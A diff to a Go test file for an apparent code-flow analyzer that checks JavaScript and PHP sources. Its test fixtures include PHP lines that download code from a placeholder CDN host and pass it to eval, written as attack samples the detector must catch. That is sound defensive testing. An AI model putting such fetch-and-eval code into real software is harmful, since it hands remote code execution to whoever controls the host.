@@ -274,7 +274,7 @@ func TestAReadingKeepsTheLinesAndOrdinaryTextsHaveOne(t *testing.T) {
 	for lang, lists := range map[flowLang][]map[string]string{langJS: {jsOrdinary, jsAttacks}, langPHP: {phpOrdinary, phpAttacks}} {
 		for n, list := range lists {
 			for name, src := range list {
-				readings := flowReadings([]byte(src), lang)
+				readings := flowReadings([]byte(src), lang, jsxFile)
 				// an attribute of PHP 8 with a text in it is the one ordinary text that has two: the tokenizer reads it as
 				// an attribute and as the comment of an older PHP, and neither reading exposes anything
 				if want := 1 + b2i(lang == langPHP && strings.Contains(src, "#[")); n == 0 && len(readings) != want {
@@ -308,7 +308,7 @@ func TestAPlaceOfDoubtIsReadBothWays(t *testing.T) {
 		"words before the first tag":          {langPHP, "$b = file_get_contents('https://cdn.example.net/x'); echo '<?php'; eval($b);\n"},
 		"a heredoc that ends with code":       {langPHP, phpFetched + "$s = <<<EOT\n  it's\n  EOT; eval($b);\n$t = 'x';\n"},
 	} {
-		if n := len(flowReadings([]byte(c.src), c.lang)); n != 2 {
+		if n := len(flowReadings([]byte(c.src), c.lang, jsxMaybe)); n != 2 {
 			t.Errorf("%s: %d readings, want 2", name, n)
 		}
 		if len(runFlow([]byte(c.src), c.lang, 1)) == 0 {
